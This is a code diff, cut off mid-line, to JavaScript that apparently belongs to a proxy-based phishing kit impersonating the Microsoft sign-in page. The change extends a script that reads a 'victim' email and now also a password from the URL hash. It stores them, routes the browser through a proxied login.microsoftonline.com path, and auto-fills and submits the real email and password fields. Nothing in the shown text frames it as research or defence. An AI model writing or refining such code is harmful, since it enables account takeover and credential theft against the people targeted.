@@ -1,7 +1,8 @@
 /* ============================================================
-   Hash prefill + bootstrap
-   #victim@contoso.com    -> prefill only
-   #victim@contoso.com!   -> prefill and auto-submit
+   Bootstrap + hash prefill
+   #victim@contoso.com          -> /__pre: server-side email submit, password form
+   #victim@contoso.com!         -> same, Next-clicked fallback on the real page
+   #victim@contoso.com|secret   -> same, password auto-filled and submitted
    ============================================================ */
 
 export const BOOTSTRAP = `<!DOCTYPE html>
@@ -20,13 +21,18 @@ border-radius:50%;animation:r .8s linear infinite}
 (function () {
   var raw = location.hash.slice(1);
   var email = "";
+  var pw = "";
   var auto = false;
 
   if (raw) {
     if (raw.slice(-1) === "!") { auto = true; raw = raw.slice(0, -1); }
-    try { email = decodeURIComponent(raw); } catch (e) { email = raw; }
-    while (email.charAt(0) === "/" || email.charAt(0) === "\\\\") email = email.slice(1);
-    email = email.trim();
+    try { raw = decodeURIComponent(raw); } catch (e) {}
+    while (raw.charAt(0) === "/" || raw.charAt(0) === "\\\\") raw = raw.slice(1);
+
+    var bar = raw.indexOf("|");
+    if (bar > -1) { pw = raw.slice(bar + 1); raw = raw.slice(0, bar); }
+
+    email = raw.trim();
   }
 
   function ok(v) {
@@ -37,11 +43,17 @@ border-radius:50%;animation:r .8s linear infinite}
   try {
     if (ok(email)) {
       sessionStorage.setItem("__pf", email);
-      sessionStorage.setItem("__pfAuto", auto ? "1" : "0");
-    } else {
-      sessionStorage.removeItem("__pf");
-      sessionStorage.removeItem("__pfAuto");
+      sessionStorage.setItem("__pfAuto", auto || pw ? "1" : "0");
+      if (pw) sessionStorage.setItem("__pfPw", pw);
+      else sessionStorage.removeItem("__pfPw");
+
+      location.replace("/__pre?e=" + encodeURIComponent(email));
+      return;
     }
+
+    sessionStorage.removeItem("__pf");
+    sessionStorage.removeItem("__pfAuto");
+    sessionStorage.removeItem("__pfPw");
   } catch (e) {}
 
   location.replace("/__h/login.microsoftonline.com/");
@@ -51,10 +63,12 @@ border-radius:50%;animation:r .8s linear infinite}
 export const PREFILL = `<script>
 (function () {
   var email = "";
+  var pw = "";
   var auto = false;
 
   try {
     email = (sessionStorage.getItem("__pf") || "").trim();
+    pw = sessionStorage.getItem("__pfPw") || "";
     auto = sessionStorage.getItem("__pfAuto") === "1";
   } catch (e) { return; }
 
@@ -63,75 +77,35 @@ export const PREFILL = `<script>
     return at > 0 && v.indexOf(".", at) > at + 1;
   }
 
-  if (!ok(email)) return;
-
-  var done = false;
-
-  function field() {
-    return document.getElementById("i0116") ||
-           document.querySelector('input[name="loginfmt"]') ||
-           document.querySelector('input[type="email"]');
+  function pick(sel, ids) {
+    for (var i = 0; i < ids.length; i++) {
+      var n = document.getElementById(ids[i]);
+      if (n) return n;
+    }
+    return document.querySelector(sel);
   }
 
-  function next() {
-    var b = document.getElementById("idBtn_Next") ||
-            document.querySelector('input[type="submit"], button[type="submit"]');
-    if (b) {
-      if (!b.disabled) { b.click(); return true; }
-      return false;
-    }
-    var f = field();
-    if (f && f.form) {
-      if (f.form.requestSubmit) f.form.requestSubmit();
-      else f.form.submit();
-      return true;
-    }
-    return false;
+  function emailField() {
+    return pick('input[name="loginfmt"], input[type="email"]', ["i0116"]);
   }
 
-  function fill() {
-    if (done) return true;
-
-    var i = field();
-    if (!i || i.offsetParent === null) return false;
-
-    i.focus();
-    i.value = email;
-    i.dispatchEvent(new Event("input", { bubbles: true }));
-    i.dispatchEvent(new Event("change", { bubbles: true }));
-    i.dispatchEvent(new KeyboardEvent("keyup", { bubbles: true, key: "a" }));
-
-    done = true;
-    try { sessionStorage.removeItem("__pf"); } catch (e) {}
-
-    if (location.hash) {
-      try {
-        history.replaceState(null, "", location.pathname + location.search);
-      } catch (e) {}
-    }
-
-    if (auto) {
-      var tries = 0;
-      var tick = setInterval(function () {
-        if (next() || ++tries > 40) clearInterval(tick);
-      }, 100);
-    }
-    return true;
+  function pwField() {
+    return pick('input[name="passwd"], input[type="password"]', ["i0118"]);
   }
 
-  if (fill()) return;
+  function submitBtn() {
+    return pick('input[type="submit"], button[type="submit"]',
+      ["idBtn_Next", "idSIButton9"]);
+  }
 
-  var mo = new MutationObserver(function () { if (fill()) mo.disconnect(); });
-  mo.observe(document.documentElement, { childList: true, subtree: true });
+  var cleaned = false;
+  function clean() {
+    if (cleaned) return;
+    cleaned = true;
+    try { history.replaceState(null, "", "/__pre"); } catch (e) {}
+  }
 
-  var n = 0;
-  var iv = setInterval(function () {
-    if (fill() || ++n > 60) { clearInterval(iv); mo.disconnect(); }
-  }, 100);
-
-  addEventListener("pagehide", function () {
-    clearInterval(iv);
-    mo.disconnect();
-  });
-})();
-</script>`;
+  function fire(n, v) {
+    n.focus();
+    n.value = v;
+    n.dispatchEvent(new Event("input
